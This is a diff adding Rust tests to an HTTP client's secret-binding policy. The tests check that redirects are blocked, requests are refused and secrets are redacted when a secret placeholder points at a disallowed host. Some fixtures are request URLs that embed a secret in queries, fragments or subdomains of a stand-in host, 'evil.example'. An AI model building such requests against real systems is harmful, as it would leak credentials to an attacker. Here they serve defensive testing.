@@ -25176,6 +25176,110 @@ fn refused_redirect_redacts_literal_credential_embedded_in_origin() {
 }
 
 #[test]
+fn bound_secret_multiline_form_quote_blocks_redirect() {
+    let dir = TestDir::new("policy-form-multiline-quote");
+    let source = TestServer::start();
+    let target = TestServer::start();
+    dir.write("suzi.toml", "[secrets.hosts]\napi = [\"127.0.0.1\"]\n");
+    dir.write(
+        "form.http",
+        &format!(
+            "POST {}/redirect-to-port-307?port={}\nContent-Type: application/x-www-form-urlencoded\n\nnote=\"unterminated\n&{{{{secret:api}}}}=literal-form-password-999\n&other=\"world\"\n",
+            source.base(),
+            target.addr.port()
+        ),
+    );
+    let out = suzi_with_env(
+        dir.path(),
+        &["run", "form.http", "--json"],
+        &[("SUZI_SECRET_API", "password")],
+    );
+    assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+    let doc = json(&out);
+    let error = doc["results"][0]["error"].as_str().unwrap_or("");
+    assert!(error.contains("blocked redirect"), "{error}");
+    assert!(!stdout(&out).contains("literal-form-password-999"));
+    assert_eq!(target.request_count(), 0);
+}
+
+#[test]
+fn main_url_mixed_query_and_fragment_literals_redacted() {
+    let dir = TestDir::new("policy-main-url-query-fragment");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\napi = [\"api.example.test\"]\n",
+    );
+    let secret = "abcdef77";
+    for (file, url, forbidden) in [
+        (
+            "query-value.http",
+            "https://x.evil.example/?token=prefix{{secret:api}}suffix",
+            &["prefix", "suffix"][..],
+        ),
+        (
+            "query-key.http",
+            "https://x.evil.example/?{{secret:api}}=literal-query-value-999",
+            &["literal-query-value-999"][..],
+        ),
+        (
+            "fragment.http",
+            "https://x.evil.example/path#{{secret:api}}literal-frag-999",
+            &["literal-frag-999"][..],
+        ),
+    ] {
+        dir.write(file, &format!("GET {url}\n"));
+        for dry in [true, false] {
+            let mut args = vec!["run", file, "--json"];
+            if dry {
+                args.insert(2, "--dry-run");
+            }
+            let out = suzi_with_env(dir.path(), &args, &[("SUZI_SECRET_API", secret)]);
+            assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+            let doc = json(&out);
+            let rendered_url = doc["results"][0]["url"].as_str().unwrap_or("");
+            assert!(rendered_url.contains("***"), "{rendered_url}");
+            let rendered = stdout(&out) + &stderr(&out);
+            assert!(!rendered.contains(secret), "{rendered}");
+            for needle in forbidden {
+                assert!(!rendered_url.contains(needle), "{rendered_url}");
+                assert!(!rendered.contains(needle), "{rendered}");
+            }
+        }
+    }
+}
+
+#[test]
+fn main_url_short_mixed_host_literal_redacted_in_error_and_url() {
+    let dir = TestDir::new("policy-main-url-short-host");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\napi = [\"api.example.test\"]\n",
+    );
+    let secret = "abcdef77";
+    dir.write(
+        "main.http",
+        "GET https://abc{{secret:api}}.evil.example/?k={{secret:api}}\n",
+    );
+    for dry in [true, false] {
+        let mut args = vec!["run", "main.http", "--json"];
+        if dry {
+            args.insert(2, "--dry-run");
+        }
+        let out = suzi_with_env(dir.path(), &args, &[("SUZI_SECRET_API", secret)]);
+        assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+        let doc = json(&out);
+        let error = doc["results"][0]["error"].as_str().unwrap_or("");
+        let rendered_url = doc["results"][0]["url"].as_str().unwrap_or("");
+        assert!(error.contains("refused GET"), "{error}");
+        assert!(rendered_url.contains("***"), "{rendered_url}");
+        for value in [error, rendered_url] {
+            assert!(!value.to_ascii_lowercase().contains("abc"), "{value}");
+        }
+        assert!(!stdout(&out).to_ascii_lowercase().contains("abc"));
+    }
+}
+
+#[test]
 fn main_url_mixed_host_literal_redacted_in_refusal_and_url() {
     let dir = TestDir::new("policy-main-url-mixed-host");
     dir.write(
